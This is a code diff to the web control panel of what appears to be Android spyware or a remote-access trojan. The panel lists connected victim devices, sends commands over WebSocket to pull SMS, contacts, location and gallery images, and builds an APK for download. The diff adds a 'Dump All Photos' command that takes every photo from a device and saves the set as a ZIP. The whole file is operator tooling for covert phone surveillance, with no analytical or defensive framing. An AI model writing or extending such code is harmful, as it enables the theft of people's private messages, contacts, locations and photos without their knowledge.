+    let title=document.getElementById('panel-title').textContent.trim();
+    if(title.includes('SMS'))fname=lastDeviceId+'_sms.txt';
+    else if(title.includes('CONTACTS'))fname=lastDeviceId+'_contacts.txt';
+    else fname=lastDeviceId+'_data.txt';
+  } else if(lastDataType==='loc'){
+    fname=lastDeviceId+'_location.txt';
+  }
+  let blob=new Blob([lastData],{type:'text/plain'});
+  let a=document.createElement('a');
+  a.href=URL.createObjectURL(blob);
+  a.download=fname;
+  a.click();
+  URL.revokeObjectURL(a.href);
 }
 
+// DEVICES
 function renderDevices(devices){
   let container=document.getElementById('devices');
-  let count=document.getElementById('node-count');
-  count.textContent=devices.length+(devices.length===1?' node':' nodes');
+  document.getElementById('node-count').textContent=devices.length+(devices.length===1?' node':' nodes');
   if(devices.length===0){container.innerHTML='<div class="no-dev">No devices connected<br>waiting for agents…</div>';return;}
   container.innerHTML='';
   devices.forEach(dev=>{
@@ -490,7 +437,10 @@ function renderDevices(devices){
           <svg viewBox="0 0 16 16" fill="none"><rect x="1" y="2" width="14" height="12" rx="2" stroke="currentColor" stroke-width="1.3"/><circle cx="5" cy="6" r="1.4" stroke="currentColor" stroke-width="1.3"/><path d="M1 12l4-4 3 3 2-2 5 5" stroke="currentColor" stroke-width="1.3" stroke-linecap="round" stroke-linejoin="round"/></svg>Gallery
         </button>
         <button class="cmd" onclick="sendCmd('${dev.id}','get_location')">
-          <svg viewBox="0 0 16 16" fill="none"><circle cx="8" cy="7" r="2" stroke="currentColor" stroke-width="1.3"/><path d="M8 1C5.2 1 3 3.2 3 6c0 3.5 5 9 5 9s5-5.5 5-9c0-2.8-2.2-5-5-5z" stroke="currentColor" stroke-width="1.3" stroke-linejoin="round"/></svg>Location
+          <svg viewBox="0 0 16 16" fill="none"><circle cx="8" cy="7" r="2.5" stroke="currentColor" stroke-width="1.3"/><path d="M8 2a5 5 0 015 5c0 3-5 8-5 8S3 10 3 7a5 5 0 015-5z" stroke="currentColor" stroke-width="1.3" stroke-linejoin="round"/></svg>Location
+        </button>
+        <button class="cmd cmd-full" onclick="sendCmd('${dev.id}','dump_gallery')">
+          <svg viewBox="0 0 16 16" fill="none"><rect x="1" y="2" width="14" height="12" rx="2" stroke="currentColor" stroke-width="1.3"/><path d="M1 10l4-4 3 3 2-2 5 5" stroke="currentColor" stroke-width="1.3" stroke-linecap="round" stroke-linejoin="round"/><path d="M8 6v4M6 8l2 2 2-2" stroke="currentColor" stroke-width="1.2" stroke-linecap="round" stroke-linejoin="round"/></svg>Dump All Photos
         </button>
       </div>`;
     container.appendChild(div);
@@ -498,44 +448,213 @@ function renderDevices(devices){
 }
 
 function sendCmd(deviceId,action){
-  currentDevice=deviceId;
-  if(action==='get_location'){
-    showTerminal('Getting location for '+deviceId+'...');
+  currentDevice=deviceId;lastDeviceId=deviceId;
+  if(action==='dump_gallery'){
+    startDump(deviceId);
     if(ws&&ws.readyState===WebSocket.OPEN)
-      ws.send(JSON.stringify({type:'command',target:deviceId,action:'get_location',index:0}));
+      ws.send(JSON.stringify({type:'command',target:deviceId,action:'dump_gallery',index:0}));
     return;
   }
   if(action==='get_gallery'){
     galleryIndex=0;galleryWaiting=true;
-    document.getElementById('panel-title').innerHTML='<svg width="13" height="13" viewBox="0 0 14 14" fill="none"><rect x="1" y="1" width="12" height="12" rx="2" stroke="currentColor" stroke-width="1.3"/><circle cx="4.5" cy="4.5" r="1.4" stroke="currentColor" stroke-width="1.3"/><path d="M1 10l3-3 2 2 3-3 4 4" stroke="currentColor" stroke-width="1.3" stroke-linecap="round" stroke-linejoin="round"/></svg> GALLERY';
-    document.getElementById('output-box').style.display='none';
+    hideAll();
+    setTitle('<svg width="13" height="13" viewBox="0 0 14 14" fill="none"><rect x="1" y="1" width="12" height="12" rx="2" stroke="currentColor" stroke-width="1.3"/><circle cx="4.5" cy="4.5" r="1.4" stroke="currentColor" stroke-width="1.3"/><path d="M1 10l3-3 2 2 3-3 4 4" stroke="currentColor" stroke-width="1.3" stroke-linecap="round" stroke-linejoin="round"/></svg> GALLERY');
     document.getElementById('gallery-viewer').style.display='flex';
     document.getElementById('gallery-loading').style.display='block';
     document.getElementById('gallery-img').style.display='none';
     document.getElementById('gallery-counter').textContent='— / —';
     document.getElementById('btn-prev').disabled=true;
     document.getElementById('btn-next').disabled=true;
-  }else{
-    showTerminal('→ sending '+action+' to '+deviceId+'…');
+  } else if(action==='get_location'){
+    hideAll();
+    setTitle('<svg width="13" height="13" viewBox="0 0 16 16" fill="none"><circle cx="8" cy="7" r="2.5" stroke="currentColor" stroke-width="1.4"/><path d="M8 2a5 5 0 015 5c0 3-5 8-5 8S3 10 3 7a5 5 0 015-5z" stroke="currentColor" stroke-width="1.4"/></svg> LOCATION');
+    document.getElementById('loc-lat').textContent='fetching…';
+    document.getElementById('loc-lng').textContent='fetching…';
+    document.getElementById('loc-acc').textContent='—';
+    document.getElementById('loc-map-link').href='#';
+    document.getElementById('loc-viewer').style.display='flex';
+  } else {
+    let titleMap={get_sms:'SMS',get_contacts:'CONTACTS'};
+    let lbl=titleMap[action]||action.toUpperCase();
+    setTitle('<svg width="13" height="13" viewBox="0 0 14 14" fill="none"><rect x="1" y="2" width="12" height="10" rx="2" stroke="currentColor" stroke-width="1.3"/><path d="M4 5l2 2-2 2M7 9h3" stroke="currentColor" stroke-width="1.3" stroke-linecap="round" stroke-linejoin="round"/></svg> '+lbl);
+    hideAll();
+    let box=document.getElementById('output-box');
+    box.style.display='block';
+    box.innerHTML='<span class="idle">Fetching '+lbl.toLowerCase()+' from '+deviceId+'…</span>';
+    lastData='';lastDataType='txt';
   }
   if(ws&&ws.readyState===WebSocket.OPEN)
     ws.send(JSON.stringify({type:'command',target:deviceId,action:action,index:0}));
 }
 
-function clearOutput(){
-  document.getElementById('output-box').innerHTML='<span class="idle">Waiting for data…</span>';
-  document.getElementById('output-box').style.display='block';
-  document.getElementById('gallery-viewer').style.display='none';
-  document.getElementById('panel-title').innerHTML='<svg width="13" height="13" viewBox="0 0 14 14" fill="none"><rect x="1" y="2" width="12" height="10" rx="2" stroke="currentColor" stroke-width="1.3"/><path d="M4 5l2 2-2 2M7 9h3" stroke="currentColor" stroke-width="1.3" stroke-linecap="round" stroke-linejoin="round"/></svg> TERMINAL';
-  currentDevice=null;galleryIndex=0;
+// DUMP GALLERY
+function startDump(deviceId){
+  dumpImages=[];dumpTotal=0;dumpReceived=0;dumpActive=true;
+  hideAll();
+  setTitle('<svg width="13" height="13" viewBox="0 0 14 14" fill="none"><rect x="1" y="1" width="12" height="12" rx="2" stroke="currentColor" stroke-width="1.3"/><path d="M1 10l3-3 2 2 3-3 4 4" stroke="currentColor" stroke-width="1.3" stroke-linecap="round" stroke-linejoin="round"/></svg> DUMPING PHOTOS');
+  let box=document.getElementById('output-box');
+  box.style.display='block';
+  box.innerHTML='<span class="idle">Starting dump… requesting all photos from '+deviceId+'</span>';
 }
 
+function handleDumpImage(msg){
+  if(!dumpActive)return;
+  if(dumpTotal===0){
+    dumpTotal=msg.total;
+    if(dumpTotal===0){
+      showTerminal('No photos found on device.');
+      dumpActive=false;return;
+    }
+  }
+  dumpImages.push({b64:msg.image, index:msg.index});
+  dumpReceived++;
+  // update progress
+  let pct=Math.round((dumpReceived/dumpTotal)*100);
+  let box=document.getElementById('output-box');
+  box.innerHTML='';
+  box.appendChild(document.createTextNode(
+    'Dumping photos: '+dumpReceived+' / '+dumpTotal+' ('+pct+'%)\n\n'+
+    '█'.repeat(Math.floor(pct/5))+'░'.repeat(20-Math.floor(pct/5))+' '+pct+'%'
+  ));
+  if(dumpReceived>=dumpTotal){
+    dumpActive=false;
+    box.innerHTML='';
+    box.appendChild(document.createTextNode(
+      '✓ Dump complete: '+dumpTotal+' photos received\nClick "⬇ Save ZIP" to download all'
+    ));
+    let dlBtn=document.getElementById('btn-download');
+    dlBtn.textContent='⬇ Save ZIP';
+    dlBtn.style.display='block';
+    lastDataType='dump';
+    setTitle('<svg width="13" height="13" viewBox="0 0 14 14" fill="none"><rect x="1" y="1" width="12" height="12" rx="2" stroke="currentColor" stroke-width="1.3"/><path d="M1 10l3-3 2 2 3-3 4 4" stroke="currentColor" stroke-width="1.3" stroke-linecap="round" stroke-linejoin="round"/></svg> DUMP COMPLETE ('+dumpTotal+' photos)');
+  }
+}
+
+async function downloadDumpAsZip(){
+  // Simple zip builder without external library
+  // Each image stored as uncompressed entry
+  let entries=[];
+  for(let img of dumpImages){
+    let bytes=b64ToBytes(img.b64);
+    let fname='photo_'+(img.index+1).toString().padStart(4,'0')+'.jpg';
+    entries.push({name:fname,data:bytes});
+  }
+  let zip=buildZip(entries);
+  let blob=new Blob([zip],{type:'application/zip'});
+  let a=document.createElement('a');
+  a.href=URL.createObjectURL(blob);
+  a.download=lastDeviceId+'_photos_'+dumpTotal+'.zip';
+  a.click();
+  URL.revokeObjectURL(a.href);
+}
+
+function b64ToBytes(b64){
+  let bin=atob(b64.replace(/\s/g,''));
+  let bytes=new Uint8Array(bin.length);
+  for(let i=0;i<bin.length;i++)bytes[i]=bin.charCodeAt(i);
+  return bytes;
+}
+
+function buildZip(entries){
+  // Build a valid ZIP file manually (store method, no compression)
+  let parts=[];
+  let centralDir=[];
+  let offset=0;
+
+  function str2bytes(s){
+    let b=new Uint8Array(s.length);
+    for(let i=0;i<s.length;i++)b[i]=s.charCodeAt(i)&0xff;
+    return b;
+  }
+  function u16(n){let b=new Uint8Array(2);new DataView(b.buffer).setUint16(0,n,true);return b;}
+  function u32(n){let b=new Uint8Array(4);new DataView(b.buffer).setUint32(0,n,true);return b;}
+
+  function crc32(data){
+    let table=[];
+    for(let i=0;i<256;i++){
+      let c=i;
+      for(let j=0;j<8;j++)c=c&1?(0xEDB88320^(c>>>1)):(c>>>1);
+      table[i]=c;
+    }
+    let crc=0xFFFFFFFF;
+    for(let b of data)crc=table[(crc^b)&0xff]^(crc>>>8);
+    return (crc^0xFFFFFFFF)>>>0;
+  }
+
+  for(let e of entries){
+    let name=str2bytes(e.name);
+    let crc=crc32(e.data);
+    // Local file header
+    let lh=new Uint8Array(30+name.length);
+    let dv=new DataView(lh.buffer);
+    dv.setUint32(0,0x04034b50,true); // sig
+    dv.setUint16(4,20,true);         // version
+    dv.setUint16(6,0,true);          // flags
+    dv.setUint16(8,0,true);          // method: store
+    dv.setUint16(10,0,true);dv.setUint16(12,0,true); // time/date
+    dv.setUint32(14,crc,true);
+    dv.setUint32(18,e.data.length,true);
+    dv.setUint32(22,e.data.length,true);
+    dv.setUint16(26,name.length,true);
+    dv.setUint16(28,0,true);
+    lh.set(name,30);
+    parts.push(lh);parts.push(e.data);
+
+    // Central dir entry
+    let cd=new Uint8Array(46+name.length);
+    let cdv=new DataView(cd.buffer);
+    cdv.setUint32(0,0x02014b50,true);
+    cdv.setUint16(4,20,true);cdv.setUint16(6,20,true);
+    cdv.setUint16(8,0,true);cdv.setUint16(10,0,true);
+    cdv.setUint16(12,0,true);cdv.setUint16(14,0,true);
+    cdv.setUint32(16,crc,true);
+    cdv.setUint32(20,e.data.length,true);
+    cdv.setUint32(24,e.data.length,true);
+    cdv.setUint16(28,name.length,true);
+    cdv.setUint16(30,0,true);cdv.setUint16(32,0,true);
+    cdv.setUint16(34,0,true);cdv.setUint16(36,0,true);
+    cdv.setUint32(38,0,true);
+    cdv.setUint32(42,offset,true);
+    cd.set(name,46);
+    centralDir.push(cd);
+    offset+=30+name.length+e.data.length;
+  }
+
+  // End of central dir
+  let cdSize=centralDir.reduce((s,b)=>s+b.length,0);
+  let eocd=new Uint8Array(22);
+  let ev=new DataView(eocd.buffer);
+  ev.setUint32(0,0x06054b50,true);
+  ev.setUint16(4,0,true);ev.setUint16(6,0,true);
+  ev.setUint16(8,entries.length,true);
+  ev.setUint16(10,entries.length,true);
+  ev.setUint32(12,cdSize,true);
+  ev.setUint32(16,offset,true);
+  ev.setUint16(20,0,true);
+
+  let all=[...parts,...centralDir,eocd];
+  let total=all.reduce((s,b)=>s+b.length,0);
+  let out=new Uint8Array(total);
+  let pos=0;
+  for(let b of all){out.set(b,pos);pos+=b.length;}
+  return out;
+}
+
+function clearOutput(){
+  hideAll();
+  let box=document.getElementById('output-box');
+  box.innerHTML='<span class="idle">Waiting for data…</span>';
+  box.style.display='block';
+  setTitle('<svg width="13" height="13" viewBox="0 0 14 14" fill="none"><rect x="1" y="2" width="12" height="10" rx="2" stroke="currentColor" stroke-width="1.3"/><path d="M4 5l2 2-2 2M7 9h3" stroke="currentColor" stroke-width="1.3" stroke-linecap="round" stroke-linejoin="round"/></svg> TERMINAL');
+  currentDevice=null;galleryIndex=0;lastData='';lastDataType='';
+}
+
+// BUILD
 async function buildApk(){
   let btn=document.getElementById('build-btn');
   let status=document.getElementById('build-status');
   btn.disabled=true;
-  status.textContent='Initializing…';
-  status.style.color='var(--cyan)';
+  status.textContent='Initializing…';status.style.color='var(--cyan)';
   let res=await fetch('/api/build',{method:'POST',headers:{'Content-Type':'application/json','X-Token':sessionToken}});
   let data=await res.json();
   if(!res.ok){status.textContent='Error: '+(data.error||'build failed');status.style.color='var(--rose)';btn.disabled=false;return;}
@@ -547,14 +666,12 @@ async function buildApk(){
     let s=await r.json();
     if(s.status==='done'){
       clearInterval(buildPolling);
-      status.textContent='Ready — downloading…';
-      status.style.color='var(--emerald)';
+      status.textContent='Ready — downloading…';status.style.color='var(--emerald)';
       window.location.href='/api/build/download?token='+sessionToken;
       btn.disabled=false;
     }else if(s.status==='error'){
       clearInterval(buildPolling);
-      status.textContent='Error: '+(s.error||'build failed');
-      status.style.color='var(--rose)';
+      status.textContent='Error: '+(s.error||'build failed');status.style.color='var(--rose)';
       btn.disabled=false;
     }
   },5000);
